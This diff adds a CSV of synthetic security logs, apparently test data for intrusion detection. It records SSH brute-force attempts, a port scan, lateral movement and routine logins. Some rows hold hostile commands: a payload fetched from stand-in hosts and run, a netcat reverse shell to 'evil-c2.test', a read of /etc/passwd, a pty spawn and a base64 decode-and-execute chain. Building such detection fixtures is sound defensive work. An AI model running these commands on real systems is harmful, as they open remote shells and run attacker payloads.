@@ -1,0 +1,160 @@
+timestamp,source_ip,username,event_type,command,status,raw_message
+2024-03-15 13:00:00,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:00:55,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:01:41,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:03:17,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:05:16,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:05:34,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:05:55,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:06:31,192.168.10.55,root,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=root
+2024-03-15 13:07:52,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:08:17,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:10:01,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:10:50,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:12:22,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:12:57,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:14:45,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:15:34,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:16:39,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:17:44,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:18:42,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:19:57,192.168.10.55,admin,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=admin
+2024-03-15 13:21:33,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:22:14,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:24:11,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:26:07,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:27:28,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:28:24,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:29:31,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:30:05,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:30:41,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:32:40,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:34:16,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:35:16,192.168.10.55,ubuntu,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=ubuntu
+2024-03-15 13:36:54,192.168.10.55,pi,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=pi
+2024-03-15 13:37:55,192.168.10.55,pi,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=pi
+2024-03-15 13:39:22,192.168.10.55,pi,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=pi
+2024-03-15 13:40:16,192.168.10.55,pi,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=pi
+2024-03-15 13:41:45,192.168.10.55,pi,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=pi
+2024-03-15 13:43:20,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:44:23,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:46:12,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:47:42,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:48:05,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:49:25,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:50:48,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:52:41,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:54:34,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:55:58,192.168.10.55,oracle,ssh_login,,failure,Failed SSH login from 192.168.10.55 user=oracle
+2024-03-15 13:56:35,192.168.10.55,root,ssh_login,,success,SSH login success from 192.168.10.55 user=root
+2024-03-15 13:57:17,192.168.10.55,root,command_exec,id,success,192.168.10.55 executed: id
+2024-03-15 13:57:41,192.168.10.55,root,command_exec,uname -a,success,192.168.10.55 executed: uname -a
+2024-03-15 13:58:52,192.168.10.55,root,command_exec,cat /etc/passwd,success,192.168.10.55 executed: cat /etc/passwd
+2024-03-15 13:59:37,192.168.10.55,root,payload_download,wget http://malware-host.test/payload.sh,success,192.168.10.55 downloaded payload from malware-host.test
+2024-03-15 14:00:26,192.168.10.55,root,command_exec,chmod +x payload.sh,success,192.168.10.55 chmod +x payload.sh
+2024-03-15 14:00:45,192.168.10.55,root,command_exec,./payload.sh,success,192.168.10.55 executed payload.sh
+2024-03-15 14:01:39,192.168.10.55,root,c2_connection,nc -e /bin/sh evil-c2.test 4444,success,192.168.10.55 outbound C2 to evil-c2.test:4444
+2024-03-15 14:03:14,10.0.3.77,root,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=root
+2024-03-15 14:05:14,10.0.3.77,root,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=root
+2024-03-15 14:05:43,10.0.3.77,root,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=root
+2024-03-15 14:07:04,10.0.3.77,root,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=root
+2024-03-15 14:08:08,10.0.3.77,root,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=root
+2024-03-15 14:10:07,10.0.3.77,root,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=root
+2024-03-15 14:12:06,10.0.3.77,admin,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=admin
+2024-03-15 14:13:31,10.0.3.77,admin,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=admin
+2024-03-15 14:14:39,10.0.3.77,admin,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=admin
+2024-03-15 14:15:03,10.0.3.77,admin,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=admin
+2024-03-15 14:16:46,10.0.3.77,ubuntu,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=ubuntu
+2024-03-15 14:17:54,10.0.3.77,ubuntu,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=ubuntu
+2024-03-15 14:19:30,10.0.3.77,ubuntu,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=ubuntu
+2024-03-15 14:20:34,10.0.3.77,ubuntu,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=ubuntu
+2024-03-15 14:22:34,10.0.3.77,ubuntu,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=ubuntu
+2024-03-15 14:23:23,10.0.3.77,ubuntu,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=ubuntu
+2024-03-15 14:25:06,10.0.3.77,pi,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=pi
+2024-03-15 14:25:26,10.0.3.77,pi,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=pi
+2024-03-15 14:26:53,10.0.3.77,pi,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=pi
+2024-03-15 14:27:43,10.0.3.77,pi,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=pi
+2024-03-15 14:29:10,10.0.3.77,pi,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=pi
+2024-03-15 14:30:24,10.0.3.77,pi,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=pi
+2024-03-15 14:30:55,10.0.3.77,oracle,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=oracle
+2024-03-15 14:31:55,10.0.3.77,oracle,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=oracle
+2024-03-15 14:33:06,10.0.3.77,oracle,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=oracle
+2024-03-15 14:33:49,10.0.3.77,oracle,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=oracle
+2024-03-15 14:35:17,10.0.3.77,guest,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=guest
+2024-03-15 14:35:56,10.0.3.77,guest,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=guest
+2024-03-15 14:37:29,10.0.3.77,guest,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=guest
+2024-03-15 14:39:13,10.0.3.77,guest,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=guest
+2024-03-15 14:40:54,10.0.3.77,guest,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=guest
+2024-03-15 14:41:57,10.0.3.77,test,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=test
+2024-03-15 14:42:50,10.0.3.77,test,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=test
+2024-03-15 14:44:32,10.0.3.77,test,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=test
+2024-03-15 14:45:19,10.0.3.77,test,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=test
+2024-03-15 14:47:05,10.0.3.77,test,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=test
+2024-03-15 14:48:10,10.0.3.77,deploy,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=deploy
+2024-03-15 14:49:43,10.0.3.77,deploy,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=deploy
+2024-03-15 14:50:39,10.0.3.77,deploy,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=deploy
+2024-03-15 14:51:59,10.0.3.77,deploy,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=deploy
+2024-03-15 14:53:20,10.0.3.77,deploy,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=deploy
+2024-03-15 14:53:54,10.0.3.77,deploy,ssh_login,,failure,Failed SSH login from 10.0.3.77 user=deploy
+2024-03-15 14:54:24,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.1:22
+2024-03-15 14:54:48,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.2:22
+2024-03-15 14:56:37,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.3:22
+2024-03-15 14:57:24,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.4:22
+2024-03-15 14:57:43,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.5:22
+2024-03-15 14:58:54,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.6:22
+2024-03-15 14:59:40,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.7:22
+2024-03-15 15:00:10,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.8:22
+2024-03-15 15:00:24,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.9:22
+2024-03-15 15:01:43,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.10:22
+2024-03-15 15:02:28,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.11:22
+2024-03-15 15:04:27,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.12:22
+2024-03-15 15:05:52,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.13:22
+2024-03-15 15:06:28,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.14:22
+2024-03-15 15:07:29,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.15:22
+2024-03-15 15:09:21,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.16:22
+2024-03-15 15:09:32,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.17:22
+2024-03-15 15:10:18,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.18:22
+2024-03-15 15:10:48,172.16.4.200,,network_scan,,unknown,Connection attempt from 172.16.4.200 to 10.10.0.19:22
+2024-03-15 15:11:27,10.5.5.5,alice,ssh_login,,success,SSH login success 10.5.5.5 user=alice
+2024-03-15 15:12:36,10.5.5.5,alice,command_exec,sudo su -,failure,10.5.5.5 alice tried sudo su
+2024-03-15 15:13:46,10.5.5.5,alice,command_exec,"python -c 'import pty; pty.spawn(""/bin/sh"")'",success,10.5.5.5 python pty spawn
+2024-03-15 15:14:57,10.20.0.5,svc_account,ssh_login,,success,Lateral: 10.20.0.5 → 10.10.0.1 via SSH
+2024-03-15 15:16:51,10.20.0.5,svc_account,command_exec,id,success,10.20.0.5 id on 10.10.0.1
+2024-03-15 15:18:17,10.20.0.5,svc_account,ssh_login,,success,Lateral: 10.20.0.5 → 10.10.0.2 via SSH
+2024-03-15 15:20:16,10.20.0.5,svc_account,command_exec,id,success,10.20.0.5 id on 10.10.0.2
+2024-03-15 15:22:14,10.20.0.5,svc_account,ssh_login,,success,Lateral: 10.20.0.5 → 10.10.0.3 via SSH
+2024-03-15 15:23:28,10.20.0.5,svc_account,command_exec,id,success,10.20.0.5 id on 10.10.0.3
+2024-03-15 15:24:13,10.20.0.5,svc_account,ssh_login,,success,Lateral: 10.20.0.5 → 10.10.0.4 via SSH
+2024-03-15 15:25:12,10.20.0.5,svc_account,command_exec,id,success,10.20.0.5 id on 10.10.0.4
+2024-03-15 15:25:59,10.20.0.5,svc_account,ssh_login,,success,Lateral: 10.20.0.5 → 10.10.0.5 via SSH
+2024-03-15 15:26:25,10.20.0.5,svc_account,command_exec,id,success,10.20.0.5 id on 10.10.0.5
+2024-03-15 15:27:23,10.1.1.10,alice,ssh_login,,success,Normal login 10.1.1.10 user=alice
+2024-03-15 15:27:42,10.1.1.10,alice,command_exec,ls,success,10.1.1.10 routine ls
+2024-03-15 15:28:07,10.1.1.10,alice,command_exec,git pull,success,10.1.1.10 git pull
+2024-03-15 15:28:36,10.1.1.10,bob,ssh_login,,success,Normal login 10.1.1.10 user=bob
+2024-03-15 15:29:22,10.1.1.10,bob,command_exec,ls,success,10.1.1.10 routine ls
+2024-03-15 15:30:16,10.1.1.10,bob,command_exec,git pull,success,10.1.1.10 git pull
+2024-03-15 15:31:47,10.1.1.10,carol,ssh_login,,success,Normal login 10.1.1.10 user=carol
+2024-03-15 15:33:01,10.1.1.10,carol,command_exec,ls,success,10.1.1.10 routine ls
+2024-03-15 15:33:28,10.1.1.10,carol,command_exec,git pull,success,10.1.1.10 git pull
+2024-03-15 15:34:33,10.1.1.11,alice,ssh_login,,success,Normal login 10.1.1.11 user=alice
+2024-03-15 15:35:23,10.1.1.11,alice,command_exec,ls,success,10.1.1.11 routine ls
+2024-03-15 15:37:20,10.1.1.11,alice,command_exec,git pull,success,10.1.1.11 git pull
+2024-03-15 15:38:21,10.1.1.11,bob,ssh_login,,success,Normal login 10.1.1.11 user=bob
+2024-03-15 15:39:19,10.1.1.11,bob,command_exec,ls,success,10.1.1.11 routine ls
+2024-03-15 15:39:41,10.1.1.11,bob,command_exec,git pull,success,10.1.1.11 git pull
+2024-03-15 15:40:18,10.1.1.11,carol,ssh_login,,success,Normal login 10.1.1.11 user=carol
+2024-03-15 15:42:07,10.1.1.11,carol,command_exec,ls,success,10.1.1.11 routine ls
+2024-03-15 15:42:23,10.1.1.11,carol,command_exec,git pull,success,10.1.1.11 git pull
+2024-03-15 15:43:59,10.1.1.12,alice,ssh_login,,success,Normal login 10.1.1.12 user=alice
+2024-03-15 15:45:45,10.1.1.12,alice,command_exec,ls,success,10.1.1.12 routine ls
+2024-03-15 15:47:40,10.1.1.12,alice,command_exec,git pull,success,10.1.1.12 git pull
+2024-03-15 15:49:18,10.1.1.12,bob,ssh_login,,success,Normal login 10.1.1.12 user=bob
+2024-03-15 15:50:50,10.1.1.12,bob,command_exec,ls,success,10.1.1.12 routine ls
+2024-03-15 15:52:19,10.1.1.12,bob,command_exec,git pull,success,10.1.1.12 git pull
+2024-03-15 15:54:18,10.1.1.12,carol,ssh_login,,success,Normal login 10.1.1.12 user=carol
+2024-03-15 15:56:09,10.1.1.12,carol,command_exec,ls,success,10.1.1.12 routine ls
+2024-03-15 15:58:00,10.1.1.12,carol,command_exec,git pull,success,10.1.1.12 git pull
+2024-03-15 15:59:31,192.168.20.100,deploy,ssh_login,,success,SSH login 192.168.20.100 user=deploy
+2024-03-15 16:01:13,192.168.20.100,deploy,command_exec,curl -O http://evil-c2.test/update.elf,success,192.168.20.100 curl download .elf from evil-c2.test
+2024-03-15 16:02:13,192.168.20.100,deploy,command_exec,base64 -d encoded_payload > /tmp/x && chmod +x /tmp/x && /tmp/x,success,192.168.20.100 base64 decode and exec
